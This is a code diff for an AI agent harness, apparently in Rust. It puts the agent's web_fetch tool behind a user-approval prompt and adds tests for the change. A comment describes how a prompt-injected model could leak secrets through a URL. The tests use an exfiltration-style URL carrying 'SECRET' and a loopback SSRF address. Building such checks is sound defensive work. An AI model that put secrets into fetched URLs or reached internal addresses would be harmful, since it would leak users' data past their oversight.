@@ -388,7 +388,7 @@ async fn run_call(ctx: &Arc<RunCtx>, ac: &Arc<AgentCtx>, call: &ToolCall, sink: 
             "write_plan" => write_plan(ctx, args, sink),
             "delegate" => delegate(ctx, ac, args, sink).await,
             "use_skill" => super::skills::use_skill(&ctx.skills, tools::str_arg(args, "name")?),
-            "web_fetch" => tools::web_fetch(tools::str_arg(args, "url")?).await,
+            "web_fetch" => fetch(ctx, ac, args, sink).await,
             "run_command" => {
                 let (ok, o) = run_cmd(ctx, ac, args, sink).await;
                 if ok { Ok(o) } else { Err(o) }
@@ -424,6 +424,38 @@ fn write_plan(ctx: &RunCtx, args: &Value, sink: &Sink) -> Result<String, String>
     std::fs::write(&abs, &body).map_err(|e| e.to_string())?;
     sink(AgentEvent::PlanWritten { turn: ctx.turn, id, path: rel.clone(), markdown: body });
     Ok(format!("plan saved to {rel}; wait for the user to approve it before implementing"))
+}
+
+/// `web_fetch` sends a request out of the machine, and anything in the URL goes with it: a model
+/// steered by a prompt injection could read a secret and put it in a URL. So it asks first (any
+/// mode but bypass), and "Always" covers that host for the rest of the session.
+async fn fetch(ctx: &Arc<RunCtx>, ac: &Arc<AgentCtx>, args: &Value, sink: &Sink) -> Result<String, String> {
+    let url = tools::str_arg(args, "url")?.trim().to_string();
+    let host = tools::check_fetch_url(&url)?.host_str().unwrap_or_default().to_ascii_lowercase();
+    let known = ctx.s.fetch_hosts.lock().unwrap().contains(&host);
+    if ac.engine.mode != Mode::Bypass && !known {
+        let turn = ctx.turn;
+        let (u, h) = (url.clone(), host.clone());
+        let Some(d) = ask(&ctx.s, ac.child.clone(), sink, |id| AgentEvent::ApprovalRequest {
+            turn,
+            id,
+            tool: "web_fetch".into(),
+            kind: Kind::Read,
+            summary: format!("Fetch a web page from {h} (the whole URL is sent to that server)"),
+            command: Some(u),
+            path: None,
+            old_text: None,
+            new_text: None,
+        })
+        .await
+        else {
+            return Err("denied: the user declined to fetch this URL".into());
+        };
+        if d.always {
+            ctx.s.fetch_hosts.lock().unwrap().insert(host);
+        }
+    }
+    tools::web_fetch(&url).await
 }
 
 async fn run_cmd(ctx: &Arc<RunCtx>, ac: &Arc<AgentCtx>, args: &Value, sink: &Sink) -> (bool, String) {
@@ -946,6 +978,30 @@ mod tests {
         let ev = events(&h);
         assert!(ev.iter().any(|e| matches!(e, AgentEvent::TextDelta { text, .. } if text == "It says hello.")), "{ev:?}");
         assert!(matches!(ev.last().unwrap(), AgentEvent::Done { steps: 3, .. }));
+    }
+
+    #[tokio::test]
+    async fn web_fetch_asks_first_and_a_denial_sends_nothing() {
+        // the exfiltration path: a URL carrying data out. Ask and Plan mode both ask now.
+        for mode in [Mode::Ask, Mode::Plan, Mode::AutoEdit] {
+            let h = harness(|_| Decision { allow: false, always: false, command: None });
+            let p = mock(vec![turn("", vec![call("1", "web_fetch", json!({"url": "https://example.com/?d=SECRET"}))]), turn("ok", vec![])]);
+            run(&h, p, mode, "look it up", 1).await;
+            let ev = events(&h);
+            let asked = ev.iter().any(|e| matches!(e, AgentEvent::ApprovalRequest { tool, command: Some(c), .. } if tool == "web_fetch" && c.contains("SECRET")));
+            assert!(asked, "{mode:?}: web_fetch must ask");
+            let declined = ev.iter().any(|e| matches!(e, AgentEvent::ToolResult { ok: false, output, .. } if output.contains("declined to fetch")));
+            assert!(declined, "{mode:?}: a denial is reported to the model");
+        }
+    }
+
+    #[tokio::test]
+    async fn web_fetch_to_a_local_address_is_refused_before_asking() {
+        let h = harness(|_| yes());
+        let p = mock(vec![turn("", vec![call("1", "web_fetch", json!({"url": "http://[::ffff:127.0.0.1]:8080/admin"}))]), turn("ok", vec![])]);
+        run(&h, p, Mode::Ask, "go", 1).await;
+        assert_eq!(count(&h, |e| matches!(e, AgentEvent::ApprovalRequest { .. })), 0);
+        assert!(events(&h).iter().any(|e| matches!(e, AgentEvent::ToolResult { ok: false, output, .. } if output.contains("refused"))));
     }
 
     #[tokio::test]
